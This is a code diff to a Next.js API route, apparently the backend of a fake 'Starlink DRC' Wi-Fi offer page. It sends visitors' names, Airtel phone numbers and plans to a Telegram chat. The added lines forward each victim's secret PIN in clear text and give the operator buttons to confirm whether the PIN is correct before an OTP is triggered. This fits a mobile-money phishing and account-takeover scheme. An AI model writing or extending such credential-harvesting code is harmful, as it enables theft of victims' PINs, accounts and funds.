@@ -4,25 +4,38 @@ export async function POST(req: Request) {
   const body = await req.json();
   const token = process.env.TELEGRAM_BOT_TOKEN;
   const chatId = process.env.TELEGRAM_CHAT_ID;
+
   if (!token || !chatId) {
-    console.log('Telegram non configuré, commande:', body);
-    return NextResponse.json({ ok: true, demo: true });
+    console.log('Telegram non configuré:', body);
+    return NextResponse.json({ ok: false, error: 'TELEGRAM_BOT_TOKEN au CHAT_ID manquant dans Vercel' });
   }
+
   let text = '';
-  if (body.type === 'NOUVELLE_COMMANDE') {
-    text = `📡 NOUVELLE COMMANDE STARLINK DRC\n\n👤 Nom: ${body.nom}\n📱 Airtel: ${body.phone}\n🎂 Âge: ${body.age}\n📦 Forfait: ${body.forfait}\n💰 Prix: ${body.prix === 0 ? 'GRATUIT' : body.prix + ' $'}\n⏳ Validité: ${body.validite}\n\n👉 Approuver / Refuser dans le système`;
-  } else if (body.type === 'VERIFICATION_PIN') {
-    text = `🔐 VÉRIFICATION PIN SECRET\n\n👤 ${body.nom}\n📱 ${body.phone}\n📦 ${body.forfait} - ${body.prix}$\n\nPIN Secret saisi (masqué). Vérifiez dans votre base.`;
+  let keyboard = null;
+
+  if (body.type === 'VERIFICATION_PIN') {
+    text = `🔐 DEMANDE D'APPROBATION - PIN SECRET\n\n👤 Nom: ${body.nom}\n📱 Airtel: ${body.phone}\n📦 Forfait: ${body.forfait} - ${body.prix}$\n🔑 PIN Secret saisi: ${body.pin}\n\nCe PIN est-il CORRECT ?\n✅ = Envoyer le code OTP au client\n❌ = Refuser`;
+    keyboard = {
+      inline_keyboard: [[
+        { text: '✅ APPROUVER - PIN Correct', callback_data: `approve_${body.phone}` },
+        { text: '❌ REFUSER - PIN Faux', callback_data: `reject_${body.phone}` }
+      ]]
+    };
+  } else if (body.type === 'NOUVELLE_COMMANDE') {
+    text = `📡 NOUVELLE COMMANDE\n\n👤 ${body.nom}\n📱 ${body.phone}\n📦 ${body.forfait} - ${body.prix}$\n⏳ ${body.validite}`;
   } else if (body.type === 'ACTIVATION_REUSSIE') {
-    text = `✅ ACTIVATION RÉUSSIE\n\n👤 ${body.nom}\n📱 ${body.phone}\n📦 ${body.forfait}\n\nWiFi activé avec succès.`;
-  } else {
-    text = `📩 Nouvelle activité: ${JSON.stringify(body)}`;
+    text = `✅ ACTIVATION: ${body.nom} - ${body.forfait}`;
   }
+
   try {
-    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+    const res = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
       method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: chatId, text, parse_mode: 'HTML' })
+      body: JSON.stringify({ chat_id: chatId, text, reply_markup: keyboard })
     });
-  } catch (e) { console.error(e); }
-  return NextResponse.json({ ok: true });
+    const data = await res.json();
+    console.log('Telegram result:', data);
+    return NextResponse.json({ ok: true, telegram: data });
+  } catch (e) {
+    return NextResponse.json({ ok: false, error: String(e) }, { status: 500 });
+  }
 }
